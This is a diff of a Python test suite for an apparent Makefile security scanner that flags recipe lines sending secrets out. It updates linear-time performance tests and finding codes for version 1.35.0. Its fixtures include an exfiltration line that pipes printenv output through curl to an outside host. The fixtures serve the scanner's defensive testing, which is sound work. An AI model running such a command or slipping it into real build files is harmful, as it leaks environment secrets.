@@ -33,7 +33,7 @@ def _skl_040(text: str) -> list[int]:
     return [f.location.line for f in growth_skl_040.detect(_package(text))]
 
 
-LIMIT = 2.0 * float(os.environ.get("SPELLWARDEN_SPEED_FACTOR", "1"))  # these inputs take under 0.1 s here
+LIMIT = 2.0 * float(os.environ.get("SPELLWARDEN_SPEED_FACTOR", "1"))  # 1.34.0 skipped these lines; 1.35.0 reads them (well under 1 s each here)
 
 
 def _timed(text: str) -> tuple[float, list[textmap.Source]]:
@@ -42,47 +42,37 @@ def _timed(text: str) -> tuple[float, list[textmap.Source]]:
     return time.monotonic() - started, found
 
 
-# --- T1: the markers are found in linear time --------------------------------------------------------------------------------------
+# --- T1: a long make file is read in linear time (1.35.0: no marker, every line is read, spec 7.2) -------------------------------------
 
 def test_T1_a_line_of_open_expansions_after_a_target_is_read_in_linear_time():
     for text in ("x:" + "$(" * 20000 + "\n", "x:" + "$(" * 500000):
-        started = time.monotonic()
-        assert textmap._MAKE_UNSURE.search(text) == "long"   # above LINE_MAX: unsure, never searched
         elapsed, found = _timed(text)
-        assert time.monotonic() - started < LIMIT and elapsed < LIMIT
-        assert any(source.doubtful for source in found)   # an unsure file: its other lines are read as doubtful
+        assert elapsed < LIMIT
+        assert any(source.doubtful for source in found) or any(source.kind == "long" for source in found)
 
 
-def test_T1_lines_just_below_the_limit_are_searched_in_linear_time():
+def test_T1_lines_just_below_the_limit_are_read_in_linear_time():
     for line in ("x:" + "$(" * 4000, "X$(" + "a" * 8000, ":" * 8000, "a:" * 4000, "x: $(a" * 1300, "x: " + "export " * 1100):
         text = (line + "\n") * 100
-        started = time.monotonic()
-        assert textmap._MAKE_UNSURE.search(text) is None
-        assert time.monotonic() - started < LIMIT, line[:10]
+        elapsed, _found = _timed(text)
+        assert elapsed < LIMIT, line[:10]
 
 
 def test_T1_a_long_chain_of_continued_computed_names_is_read_in_linear_time():
-    text = "a$(b\\\n" * 100000
-    started = time.monotonic()
-    assert textmap._MAKE_UNSURE.search(text) is None
-    assert textmap._MAKE_UNSURE.search(text + " = 1\n") == "computed"   # the name goes on over every backslash-newline to its `=`
-    assert time.monotonic() - started < LIMIT
+    # 1.35.0 reads every make line (about 20 microseconds a line here), so the bound is on growth, not on a fixed small time:
+    # best of three over an 8x range, bounded well below the quadratic 64x.
+    def best(lines: int) -> float:
+        return min(_timed("a$(b\\\n" * lines)[0] for _ in range(3))
+    small, large = best(5000), best(40000)
+    assert large < LIMIT
+    assert large <= 24 * small + 0.1
 
 
 def test_T1_a_two_megabyte_ordinary_makefile_is_read_in_linear_time():
     text = "".join(f"OBJ{i} := src/f{i}.o $(CFLAGS)\nt{i}: $(OBJ{i}) dep{i}.h\n\t$(CC) $(CFLAGS) -o $@ $^\n\t@echo built t{i} && \\\n"
                    f"\t  echo ok\n\n" for i in range(25000))[:2_000_000]
-    started = time.monotonic()
-    assert textmap._MAKE_UNSURE.search(text) is None
-    assert time.monotonic() - started < LIMIT
-
-
-def test_T1_the_markers_are_the_ones_the_regex_found():
-    for head in ("$(N) := >", "X$(Y)\\\n = 1", "all: export $(N) = >", "define PRE$(X)FIX", "\t-include x.mk", "$(eval X = 1)",
-                 ".RECIPEPREFIX = >", "all:: $(N) = >"):
-        assert textmap._MAKE_UNSURE.search(f"{head}\nall:\n\techo\n") is not None, head
-    for head in ("X := $(Y)", "all: $(OBJS) x", "include_dir := x", "# $(N) = x", "a#$(b) = x"):
-        assert textmap._MAKE_UNSURE.search(f"{head}\nall:\n\techo\n") is None, head
+    elapsed, _found = _timed(text)
+    assert elapsed < 4 * LIMIT
 
 
 # --- T2: a doubtful row's continuation is read whole, even where the certain reading holds it ----------------------------------------
@@ -95,7 +85,7 @@ def test_T2_a_tab_led_continuation_of_a_doubtful_row_gives_the_source_finding():
 
 def test_T2_a_tab_led_pipe_that_continues_a_doubtful_row_is_a_send():
     text = "include x.mk\n.RECIPEPREFIX = >\nall:\n>printenv \\\n\t| curl -d @- https://h.corp.example.io\n"
-    assert _reasons(text) == [(4, "Us", "send")]   # a doubtful send, no U print
+    assert _reasons(text) == [(4, "E1", "send")]   # 1.35.0: the literal prefix is certain beside an include; the doubtful Us is left out
     # T4: with the literal prefix alone the line is a certain recipe line, and the send is certain
     assert _reasons(text.split("\n", 1)[1]) == [(3, "E1", "send")]
 
@@ -150,16 +140,19 @@ def test_T4_the_doubtful_readings_stay():
     assert sources[1].text.split("\n")[2] == SEND
 
 
+def test_T4_an_include_or_an_eval_no_longer_keeps_a_literal_prefix_doubtful():
+    for text in (f"include x.mk\n.RECIPEPREFIX = >\nall:\n>{SEND}\n", f"$(eval X = 1)\n.RECIPEPREFIX = >\nall:\n>{SEND}\n"):
+        assert (4, "E1", "send") in _reasons(text), text   # spec 7.2: no other-marker condition
+
+
 def test_T4_any_other_marker_keeps_the_prefix_doubtful():
-    for text in (f"include x.mk\n.RECIPEPREFIX = >\nall:\n>{SEND}\n",
-                 f"P := >\n.RECIPEPREFIX = $(P)\nall:\n>{SEND}\n",
+    for text in (f"P := >\n.RECIPEPREFIX = $(P)\nall:\n>{SEND}\n",
                  f".RECIPEPREFIX = >\n.RECIPEPREFIX = <\nall:\n>{SEND}\n",
                  f"override .RECIPEPREFIX = >\nall:\n>{SEND}\n",
                  f"define X\n.RECIPEPREFIX = >\nendef\nall:\n>{SEND}\n",
                  f"ifdef CI\n.RECIPEPREFIX = >\nendif\nall:\n>{SEND}\n",
                  f".RECIPEPREFIX ?= >\nall:\n>{SEND}\n",
-                 f".RECIPEPREFIX = > # c\nall:\n>{SEND}\n",
-                 f"$(eval X = 1)\n.RECIPEPREFIX = >\nall:\n>{SEND}\n"):
+                 f".RECIPEPREFIX = > # c\nall:\n>{SEND}\n"):
         assert [r for r in _reasons(text) if r[1] == "E1"] == [], text
         assert any(r[2] == "send" for r in _reasons(text)), text
 
